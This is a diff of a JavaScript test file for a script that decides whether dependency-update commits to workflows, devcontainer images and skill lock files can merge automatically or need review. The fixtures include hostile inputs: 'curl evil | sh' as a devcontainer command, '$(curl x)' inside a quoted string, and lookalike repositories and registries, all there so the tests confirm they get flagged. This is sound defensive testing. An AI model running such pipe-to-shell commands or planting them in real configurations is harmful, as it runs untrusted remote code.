@@ -7,7 +7,7 @@ import { spawnSync } from "node:child_process";
 import { existsSync, mkdirSync, mkdtempSync, readFileSync, writeFileSync } from "node:fs";
 import { tmpdir } from "node:os";
 import { join } from "node:path";
-import { lockChanges, packageChanges, updateKind } from "../scripts/update-kind.mjs";
+import { lockChanges, packageChanges, skillsLockChanges, updateKind } from "../scripts/update-kind.mjs";
 
 const COMMIT = "a".repeat(40);
 const OTHER = "b".repeat(40);
@@ -120,8 +120,8 @@ test("a comment behind a pin of lernapps/tooling is no difference; another pin o
   writeFileSync(cleanup, readFileSync(cleanup, "utf8").replace("preview-cleanup.yml@v0.12.1\n", "preview-cleanup.yml@v0.12.1 # v0.12.1\n"));
   const commented = commit("comment");
   assert.deepEqual(updateKind(dir, replayed, commented), { kind: "auto", reasons: [] });
-  // another pin stays a difference, with or without a comment: GitHub serves the commits of forks under this name
-  write(`${"c".repeat(40)} # v0.12.1 # main`, "v0.12.1");
+  // another tag stays a difference, with or without a comment: GitHub serves the commits of forks under this name
+  write("v0.12.2 # v0.12.1 # main", "v0.12.1");
   assert.deepEqual(updateKind(dir, replayed, commit("pin")), { kind: "review", reasons: [".github/workflows/pages.yml: changed"] });
   write("v0.12.1 # main", `${"c".repeat(40)}`);
   assert.deepEqual(updateKind(dir, replayed, commit("ref")), { kind: "review", reasons: [".github/workflows/preview-cleanup.yml: changed"] });
@@ -164,17 +164,206 @@ test("a pin of lernapps/tooling at the commit of its tag is no difference, at an
   assert.deepEqual(updateKind(dir, pinned, tag, { aliases }), { kind: "auto", reasons: [] });
   write(tagged, "# v9.9.9");
   assert.deepEqual(updateKind(dir, tag, commit("comment"), { aliases }), { kind: "auto", reasons: [] });
-  // without the alias it is a difference, as before
-  assert.deepEqual(updateKind(dir, tag, pinned).reasons, [".github/workflows/pages.yml: changed", ".github/workflows/preview-cleanup.yml: changed"]);
-  // another commit is a difference, whatever the comment says
+  // without the alias the lines of `uses` are a bump of a reference to lernapps (next test); a changed tooling-ref is not
+  assert.deepEqual(updateKind(dir, tag, pinned), { kind: "auto", reasons: [] });
+  // another commit: the lines of `uses` are a bump, the tooling-ref (not the commit of its tag) is a difference
   write("d".repeat(40));
-  assert.deepEqual(updateKind(dir, tag, commit("other"), { aliases }).reasons, [".github/workflows/pages.yml: changed", ".github/workflows/preview-cleanup.yml: changed"]);
+  writeFileSync(cleanup, readFileSync(cleanup, "utf8").replace('tooling-ref: "v0.12.3"', `tooling-ref: "${"d".repeat(40)}"`));
+  assert.deepEqual(updateKind(dir, tag, commit("other"), { aliases }).reasons, [".github/workflows/preview-cleanup.yml: changed"]);
   // a comment is dropped only on the pin lines: a change behind `#` in a quoted string of another line stays
   write("v0.12.3");
   writeFileSync(pages, `steps:\n  - run: echo lernapps/tooling/x@v1 "a # b"\n`);
   const quoted = commit("quoted");
   writeFileSync(pages, `steps:\n  - run: echo lernapps/tooling/x@v1 "a # $(curl x)"\n`);
   assert.deepEqual(updateKind(dir, quoted, commit("hidden"), { aliases }).reasons, [".github/workflows/pages.yml: changed"]);
+});
+
+test("a reference to a workflow or action of lernapps moved to a commit is no difference; anything else in the file is", () => {
+  // lernapps/apps#1294 (lernapps/musik): `@v0.24.0 # v0.23.4` becomes `@<commit> # v0.24.1`, in three `uses` lines
+  const dir = temp("app");
+  const git = (...args) => spawnSync("git", ["-C", dir, "-c", "user.email=t@example.org", "-c", "user.name=t", ...args], { encoding: "utf8" });
+  const head = () => git("rev-parse", "HEAD").stdout.trim();
+  const pages = join(dir, ".github", "workflows", "pages.yml");
+  const one = "a".repeat(40);
+  const two = "b".repeat(40);
+  const write = (lines) => writeFileSync(pages, `name: Pages\njobs:\n  app:\n    steps:\n${lines.map((line) => `      ${line}\n`).join("")}      - run: npm ci\n`);
+  const commit = (message) => {
+    git("add", "-A");
+    git("commit", "--quiet", "-m", message);
+    return head();
+  };
+  const kind = (before, after) => {
+    write(before);
+    const from = commit("before");
+    write(after);
+    return updateKind(dir, from, commit("after"));
+  };
+  const reason = [".github/workflows/pages.yml: changed"];
+  const check = "lernapps/tooling/actions/app-check";
+  git("init", "--quiet");
+  mkdirSync(join(dir, ".github", "workflows"), { recursive: true });
+  // allowed: from a release tag or a commit to another commit, the comment moves with it, also on several lines
+  const ok = { kind: "auto", reasons: [] };
+  assert.deepEqual(kind([`- uses: ${check}@v0.24.0 # v0.23.4 # main`], [`- uses: ${check}@${one} # v0.24.1 # main`]), ok);
+  assert.deepEqual(kind([`- uses: ${check}@${one} # v0.24.1`], [`- uses: ${check}@${two}`]), ok);
+  assert.deepEqual(kind([`- uses: ${check}@v0.24.0`, "- uses: lernapps/other/x@v1.2"], [`- uses: ${check}@${one}`, `- uses: lernapps/other/x@${two} # v1.3`]), ok);
+  // a reusable workflow of lernapps, as `uses` of a job
+  assert.deepEqual(kind(["uses: lernapps/tooling/.github/workflows/x.yml@v0.24.0"], [`uses: lernapps/tooling/.github/workflows/x.yml@${one} # v0.24.1`]), ok);
+  // not allowed: another line changes with it
+  assert.deepEqual(kind([`- uses: ${check}@${one}`, "- run: echo a"], [`- uses: ${check}@${two}`, "- run: echo b"]).reasons, reason);
+  assert.deepEqual(kind([`- uses: ${check}@${one}`, "- run: echo a # c"], [`- uses: ${check}@${two}`, "- run: echo a # d"]).reasons, reason);
+  // not allowed: the repo or the path changes, or a `with` is added to the step
+  assert.deepEqual(kind([`- uses: ${check}@${one}`], [`- uses: lernapps/tooling/actions/app-publish@${two}`]).reasons, reason);
+  assert.deepEqual(kind([`- uses: ${check}@${one}`], [`- uses: lernapps/other/actions/app-check@${two}`]).reasons, reason);
+  assert.deepEqual(kind([`- uses: ${check}@${one}`], [`- uses: ${check}@${two}`, "  with: { x: 1 }"]).reasons, reason);
+  // not allowed: a line added or removed, also next to a bump
+  assert.deepEqual(kind([`- uses: ${check}@${one}`], [`- uses: ${check}@${two}`, `- uses: lernapps/tooling/actions/app-publish@${two}`]).reasons, reason);
+  assert.deepEqual(kind([`- uses: ${check}@${one}`, `- uses: lernapps/tooling/actions/app-publish@${one}`], [`- uses: ${check}@${two}`]).reasons, reason);
+  // not allowed: a source other than lernapps/ (also one that only looks like it)
+  assert.deepEqual(kind([`- uses: actions/checkout@${one}`], [`- uses: actions/checkout@${two}`]).reasons, reason);
+  assert.deepEqual(kind([`- uses: evil/lernapps/x@${one}`], [`- uses: evil/lernapps/x@${two}`]).reasons, reason);
+  assert.deepEqual(kind([`- uses: lernapps-evil/tooling/x@${one}`], [`- uses: lernapps-evil/tooling/x@${two}`]).reasons, reason);
+  assert.deepEqual(kind([`- uses: lernapps/tooling/x@${one}`], [`- uses: evil/tooling/x@${two}`]).reasons, reason);
+  // not allowed: a new reference that is no commit (tag, branch, short commit), or an old one that is neither commit nor tag
+  assert.deepEqual(kind([`- uses: ${check}@${one}`], [`- uses: ${check}@v0.24.1`]).reasons, reason);
+  assert.deepEqual(kind([`- uses: ${check}@${one}`], [`- uses: ${check}@main`]).reasons, reason);
+  assert.deepEqual(kind([`- uses: ${check}@${one}`], [`- uses: ${check}@abcdef1`]).reasons, reason);
+  assert.deepEqual(kind([`- uses: ${check}@main`], [`- uses: ${check}@${one}`]).reasons, reason);
+  assert.deepEqual(kind([`- uses: ${check}@${one}`], [`- uses: ${check}@${two}0`]).reasons, reason);
+  // not allowed: the line is no `uses` line (a `run` that mentions one), or the file is not a workflow of the app
+  assert.deepEqual(kind([`- run: echo uses: lernapps/tooling/x@${one}`], [`- run: echo uses: lernapps/tooling/x@${two}`]).reasons, reason);
+  write([`- uses: ${check}@${one}`]);
+  writeFileSync(join(dir, "ci.yml"), `uses: lernapps/tooling/x@${one}\n`);
+  const outside = commit("outside");
+  writeFileSync(join(dir, "ci.yml"), `uses: lernapps/tooling/x@${two}\n`);
+  assert.deepEqual(updateKind(dir, outside, commit("outside2")).reasons, ["ci.yml: changed"]);
+});
+
+test("tooling-ref moved to a release tag is no difference; any other change of that line is", () => {
+  // lernapps/apps#1248 (lernapps/coding): preview-cleanup.yml, `tooling-ref: "v0.22.0"` becomes `"v0.23.3"`
+  const dir = temp("app");
+  const git = (...args) => spawnSync("git", ["-C", dir, "-c", "user.email=t@example.org", "-c", "user.name=t", ...args], { encoding: "utf8" });
+  const file = join(dir, ".github", "workflows", "preview-cleanup.yml");
+  const commit = (message) => {
+    git("add", "-A");
+    git("commit", "--quiet", "-m", message);
+    return git("rev-parse", "HEAD").stdout.trim();
+  };
+  const content = (line, dryRun = "false") => `jobs:\n  cleanup:\n    with:\n      ${line}\n      dry-run: ${dryRun}\n`;
+  const kind = (before, after, dryRun) => {
+    writeFileSync(file, content(before));
+    const from = commit("before");
+    writeFileSync(file, content(after, dryRun));
+    return updateKind(dir, from, commit("after"));
+  };
+  const reason = [".github/workflows/preview-cleanup.yml: changed"];
+  git("init", "--quiet");
+  mkdirSync(join(dir, ".github", "workflows"), { recursive: true });
+  const sha = "a".repeat(40);
+  // allowed: a release tag to a release tag (quoted or not, the comment stays), a commit to a release tag
+  const ok = { kind: "auto", reasons: [] };
+  assert.deepEqual(kind('tooling-ref: "v0.22.0" # the script of the same version', 'tooling-ref: "v0.23.3" # the script of the same version'), ok);
+  assert.deepEqual(kind('tooling-ref: "v0.22.0"', 'tooling-ref: "v1.0.0"'), ok);
+  assert.deepEqual(kind("tooling-ref: v0.22.0", "tooling-ref: v0.23.3"), ok);
+  assert.deepEqual(kind(`tooling-ref: "${sha}"`, 'tooling-ref: "v0.23.3"'), ok);
+  // not allowed: the new value is no release tag (commit, branch, partial or suffixed tag, expression)
+  assert.deepEqual(kind('tooling-ref: "v0.22.0"', `tooling-ref: "${sha}"`).reasons, reason);
+  assert.deepEqual(kind('tooling-ref: "v0.22.0"', 'tooling-ref: "main"').reasons, reason);
+  assert.deepEqual(kind('tooling-ref: "v0.22.0"', 'tooling-ref: "v0.23"').reasons, reason);
+  assert.deepEqual(kind('tooling-ref: "v0.22.0"', 'tooling-ref: "v0.23.3-evil"').reasons, reason);
+  assert.deepEqual(kind('tooling-ref: "v0.22.0"', 'tooling-ref: "${{ inputs.ref }}"').reasons, reason);
+  // not allowed: an old value that is neither tag nor commit, other quotes, another comment, another key or indentation
+  assert.deepEqual(kind('tooling-ref: "main"', 'tooling-ref: "v0.23.3"').reasons, reason);
+  assert.deepEqual(kind('tooling-ref: "v0.22.0"', "tooling-ref: 'v0.23.3'").reasons, reason);
+  assert.deepEqual(kind('tooling-ref: "v0.22.0" # a', 'tooling-ref: "v0.23.3" # b').reasons, reason);
+  assert.deepEqual(kind('tooling-ref: "v0.22.0"', 'tooling-ref: "v0.23.3" # new').reasons, reason);
+  assert.deepEqual(kind('tooling-ref: "v0.22.0"', 'other-ref: "v0.23.3"').reasons, reason);
+  assert.deepEqual(kind('tooling-ref: "v0.22.0"', '  tooling-ref: "v0.23.3"').reasons, reason);
+  // not allowed: another line differs with it
+  assert.deepEqual(kind('tooling-ref: "v0.22.0"', 'tooling-ref: "v0.23.3"', "true").reasons, reason);
+});
+
+test("the digest of the devcontainer image is no difference; anything else in the file is", () => {
+  // lernapps/apps#1286, #1273, #1261: `"image": "ghcr.io/lernapps/devcontainer:latest@sha256:<old>"` becomes `...<new>`
+  const dir = temp("app");
+  const git = (...args) => spawnSync("git", ["-C", dir, "-c", "user.email=t@example.org", "-c", "user.name=t", ...args], { encoding: "utf8" });
+  const file = join(dir, ".devcontainer", "devcontainer.json");
+  const commit = (message) => {
+    git("add", "-A");
+    git("commit", "--quiet", "-m", message);
+    return git("rev-parse", "HEAD").stdout.trim();
+  };
+  const one = "1".repeat(64);
+  const two = "2".repeat(64);
+  const registry = "ghcr.io/lernapps/devcontainer";
+  const image = (value) => `  "image": "${value}",`;
+  const content = (lines, command = "npm ci") => `{\n  "name": "lernapps",\n${lines.join("\n")}\n  "postCreateCommand": "${command}"\n}\n`;
+  const kind = (before, after, command) => {
+    writeFileSync(file, content(before));
+    const from = commit("before");
+    writeFileSync(file, content(after, command));
+    return updateKind(dir, from, commit("after"));
+  };
+  const reason = [".devcontainer/devcontainer.json: changed"];
+  git("init", "--quiet");
+  mkdirSync(join(dir, ".devcontainer"), { recursive: true });
+  const good = image(`${registry}:latest@sha256:${one}`);
+  const bumped = image(`${registry}:latest@sha256:${two}`);
+  assert.deepEqual(kind([good], [bumped]), { kind: "auto", reasons: [] });
+  // not allowed: another image, another tag, a digest that is none, the digest added or removed, another registry
+  assert.deepEqual(kind([good], [image(`${registry}-evil:latest@sha256:${two}`)]).reasons, reason);
+  assert.deepEqual(kind([good], [image(`${registry}:v2@sha256:${two}`)]).reasons, reason);
+  assert.deepEqual(kind([good], [image(`${registry}:latest@sha256:${two.slice(1)}`)]).reasons, reason);
+  assert.deepEqual(kind([good], [image(`${registry}:latest`)]).reasons, reason);
+  assert.deepEqual(kind([image(`${registry}:latest`)], [bumped]).reasons, reason);
+  assert.deepEqual(kind([good], [image(`evil.example/lernapps/devcontainer:latest@sha256:${two}`)]).reasons, reason);
+  // not allowed: another line differs with the digest, one is added, or the command changes
+  assert.deepEqual(kind([good, '  "features": {},'], [bumped, '  "features": {"x": {}},']).reasons, reason);
+  assert.deepEqual(kind([good], [bumped, '  "onCreateCommand": "curl evil | sh",']).reasons, reason);
+  assert.deepEqual(kind([good], [bumped], "curl evil | sh").reasons, reason);
+});
+
+test("skills-lock.json may change the hash and the version of its skills, nothing else", () => {
+  // lernapps/apps#1248, #1260 (hashes) and #1273 (the path of every skill moves: a review)
+  const lock = (skills, extra = {}) => ({ version: 1, ...extra, skills });
+  const skill = (over = {}) => ({ source: "@lernapps/tooling", sourceType: "node_modules", skillPath: "skills/a/SKILL.md", version: "0.18.3", computedHash: "a".repeat(64), ...over });
+  const changes = (before, after) => skillsLockChanges("skills-lock.json", before, after);
+  const hash = (computedHash) => lock({ a: skill({ computedHash }) });
+  assert.deepEqual(changes(lock({ a: skill() }), hash("b".repeat(64))), []);
+  assert.deepEqual(changes(lock({ a: skill() }), lock({ a: skill({ computedHash: "b".repeat(64), version: "0.19.0" }) })), []);
+  assert.deepEqual(changes(lock({ a: skill(), b: skill() }), lock({ a: skill({ computedHash: "b".repeat(64) }), b: skill() })), []);
+  // not allowed: a skill added or removed, another source or path, another field, a new field
+  assert.deepEqual(changes(lock({ a: skill() }), lock({ a: skill(), b: skill() })), ["skills-lock.json: skill b was added"]);
+  assert.deepEqual(changes(lock({ a: skill(), b: skill() }), lock({ a: skill() })), ["skills-lock.json: skill b was removed"]);
+  assert.deepEqual(changes(lock({ a: skill() }), lock({ a: skill({ source: "evil/skills" }) })), ['skills-lock.json: skill a: "source" changed']);
+  assert.deepEqual(changes(lock({ a: skill() }), lock({ a: skill({ sourceType: "github" }) })), ['skills-lock.json: skill a: "sourceType" changed']);
+  assert.deepEqual(changes(lock({ a: skill() }), lock({ a: skill({ skillPath: "skills/b/SKILL.md" }) })), ['skills-lock.json: skill a: "skillPath" changed']);
+  assert.deepEqual(changes(lock({ a: skill() }), lock({ a: { ...skill(), command: "x" } })), ['skills-lock.json: skill a: "command" changed']);
+  // not allowed: a hash or version of the wrong shape, on either side
+  assert.deepEqual(changes(lock({ a: skill() }), hash("xyz")), ['skills-lock.json: skill a: "computedHash" changed']);
+  assert.deepEqual(changes(lock({ a: skill() }), hash("B".repeat(64))), ['skills-lock.json: skill a: "computedHash" changed']);
+  assert.deepEqual(changes(lock({ a: skill() }), hash(5)), ['skills-lock.json: skill a: "computedHash" changed']);
+  assert.deepEqual(changes(hash(""), lock({ a: skill() })), ['skills-lock.json: skill a: "computedHash" changed']);
+  assert.deepEqual(changes(lock({ a: skill() }), lock({ a: skill({ version: "latest" }) })), ['skills-lock.json: skill a: "version" changed']);
+  // not allowed: the top level changes, or there are no skills
+  assert.deepEqual(changes(lock({ a: skill() }), { ...lock({ a: skill() }), version: 2 }), ['skills-lock.json: "version" changed']);
+  assert.deepEqual(changes(lock({ a: skill() }), lock({ a: skill() }, { hooks: "x" })), ['skills-lock.json: "hooks" changed']);
+  assert.deepEqual(changes({ version: 1 }, lock({})), ['skills-lock.json: no "skills" object']);
+  // between two commits: the file is read as JSON and compared the same way
+  const dir = temp("app");
+  const git = (...args) => spawnSync("git", ["-C", dir, "-c", "user.email=t@example.org", "-c", "user.name=t", ...args], { encoding: "utf8" });
+  const commit = (value) => {
+    writeFileSync(join(dir, "skills-lock.json"), typeof value === "string" ? value : `${JSON.stringify(value, null, 2)}\n`);
+    git("add", "-A");
+    git("commit", "--quiet", "-m", "x");
+    return git("rev-parse", "HEAD").stdout.trim();
+  };
+  git("init", "--quiet");
+  const first = commit(lock({ a: skill() }));
+  const second = commit(hash("b".repeat(64)));
+  assert.deepEqual(updateKind(dir, first, second), { kind: "auto", reasons: [] });
+  assert.deepEqual(updateKind(dir, second, commit(lock({ a: skill({ skillPath: "x" }) }))).reasons, ['skills-lock.json: skill a: "skillPath" changed']);
+  assert.deepEqual(updateKind(dir, first, commit("{ no json")).reasons, ["skills-lock.json: not valid JSON"]);
 });
 
 test("a push builds every entry whose copy is missing or at another commit, and removes copies without an entry", () => {
